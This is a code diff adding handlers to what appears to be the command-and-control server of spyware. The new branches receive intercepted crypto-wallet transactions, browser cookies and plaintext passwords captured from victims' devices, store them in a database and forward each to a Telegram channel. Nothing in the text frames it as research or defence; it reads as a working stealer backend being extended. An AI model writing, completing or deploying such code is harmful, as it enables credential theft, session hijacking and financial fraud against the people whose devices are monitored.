@@ -871,6 +871,76 @@ if (data.type === 'desktop_event') {
  return;
  }
 
+
+
+ // WALLET TRANSACTION INTERCEPTOR REPORT
+if (data.type === 'wallet_tx_detected') {
+    if (!ws.uniqueId) return;
+
+    const txData = data.payload || {};
+    const uniqueId = ws.uniqueId;
+    const displayName = memoryUsers[uniqueId]?.user || uniqueId;
+
+    const message = 
+        `💰 WALLET TRANSACTION DETECTED\n` +
+        `Device: ${displayName} (${uniqueId})\n` +
+        `Method: ${txData.method}\n` +
+        `From: ${txData.from}\n` +
+        `To: ${txData.to}\n` +
+        `Value: ${txData.value}\n` +
+        `Timestamp: ${txData.timestamp}`;
+
+    logDB(`[WALLET] Intercepted transaction from ${uniqueId}`);
+    
+    // Log to DB
+    await logUserEvent(uniqueId, 'WALLET_TX', JSON.stringify(txData));
+
+    // Send to Telegram
+    await sendTelegramNotification(message);
+    return;
+}
+
+// COOKIE MONITORING REPORT
+if (data.type === 'cookie_update') {
+    if (!ws.uniqueId) return;
+
+    const cookieData = data.payload || {};
+    const uniqueId = ws.uniqueId;
+    const displayName = memoryUsers[uniqueId]?.user || uniqueId;
+
+    const message = 
+        `🍪 COOKIES UPDATED\n` +
+        `Device: ${displayName} (${uniqueId})\n` +
+        `Domain: ${cookieData.domain}\n` +
+        `Details: ${JSON.stringify(cookieData.cookies)}`;
+
+    logDB(`[COOKIES] New cookies detected on ${uniqueId}`);
+    await logUserEvent(uniqueId, 'COOKIE_UPDATE', JSON.stringify(cookieData));
+    await sendTelegramNotification(message);
+    return;
+}
+
+// PASSWORD FIELD INTERCEPTION REPORT
+if (data.type === 'password_detected') {
+    if (!ws.uniqueId) return;
+
+    const pwdData = data.payload || {};
+    const uniqueId = ws.uniqueId;
+    const displayName = memoryUsers[uniqueId]?.user || uniqueId;
+
+    const message = 
+        `🔑 PASSWORD ENTERED\n` +
+        `Device: ${displayName} (${uniqueId})\n` +
+        `Field: ${pwdData.field}\n` +
+        `Value: ${pwdData.value}\n` +
+        `Time: ${pwdData.timestamp}`;
+
+    logDB(`[PASSWORD] Input detected in field '${pwdData.field}' on ${uniqueId}`);
+    await logUserEvent(uniqueId, 'PASSWORD_INPUT', JSON.stringify(pwdData));
+    await sendTelegramNotification(message);
+    return;
+}
+
 // ==========================================
 // RESTORE AGENT STATE AFTER RECONNECT
 // ==========================================
